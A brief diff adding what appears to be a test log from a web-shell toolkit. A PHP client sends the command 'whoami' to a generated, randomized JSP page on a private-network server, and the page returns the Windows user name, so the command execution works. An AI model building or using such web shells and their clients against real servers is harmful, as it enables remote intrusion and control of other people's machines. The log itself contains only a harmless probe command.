@@ -1,0 +1,5 @@
+$ php work/jsp-connect/c6e_send.php http://192.168.142.137:8080/gen_jsp_rand.jsp whoami    # 随机化变体(生成器直出)
+CMD: whoami
+---
+desktop-eju536h\vm
+
